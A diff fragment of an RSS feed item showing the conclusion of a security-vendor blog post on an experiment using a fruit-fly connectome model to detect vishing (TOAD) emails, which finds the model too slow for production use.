+&lt;p style="text-align: center;font-style: italic;font-weight: normal;margin-top: -10px;"&gt;&lt;em&gt;Time needed to check one email, three models, ms, second stage (&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20200416/05-en-fly-charts.png" rel="noopener noreferrer" target="_blank"&gt;download&lt;/a&gt;)&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;Given the unconventional nature of our experiment, training time isn’t that critical and it can lag behind that of the traditional TF-IDF approach. Check time, however, is crucial when it comes to detecting TOAD attacks, and this is where our model underperforms. In practice, at a scale of hundreds of thousands of emails, a scanning speed orders of magnitude slower than modern methods falls short of what’s required for email threat detection. We could keep experimenting and fine-tuning the algorithm. But we’ve already achieved what we set out to do in this experiment. Given how difficult the model is to implement and the fact that it can’t be used in production, there’s little point in optimizing it further.&lt;/p&gt;
+&lt;h2 id="conclusion"&gt;Conclusion&lt;/h2&gt;
+&lt;p&gt;It’s easy to see why the fruit fly connectome got so much attention: it’s not every day that you get to run a computational model of a fly’s brain to play DOOM instead of chasing the fly around the kitchen with a dishcloth. But the results aren’t ready for production yet – specialized tasks still call for purpose-built methods. To protect against email-borne vishing lures, we recommend an effective email security solution like &lt;a href="https://www.kaspersky.com/enterprise-security/mail-server-security?icid=gl_sl_mail-server-security-in-post-link_sm-team_446c0e03edc3031b" rel="noopener noreferrer" target="_blank"&gt;Kaspersky Security for Mail Server&lt;/a&gt; – instead of a fruit fly brain.&lt;/p&gt;</content:encoded>
+      <guid isPermaLink="false">https://securelist.com/fruit-fly-connectome-versus-vishing-emails/122441/</guid>
+      <category>cyber</category>
+      <category>Spam and phishing</category>
+      <category>Research</category>
+      <category>Phishing</category>
+      <pubDate>Tue, 22 Dec 2026 08:00:17 +0000</pubDate>
+    <media:thumbnail url="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/21083830/fly-connectome-featured-image-990x400.jpg" /><media:content url="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/21083830/fly-connectome-featured-image-990x400.jpg" medium="image" type="image/jpeg" /><dc:creator>Roman Dedenok</dc:creator></item>
   <sy:updatePeriod>hourly</sy:updatePeriod><sy:updateFrequency>1</sy:updateFrequency><atom:link href="https://pubsubhubbub.appspot.com/" rel="hub" /></channel>
 </rss>
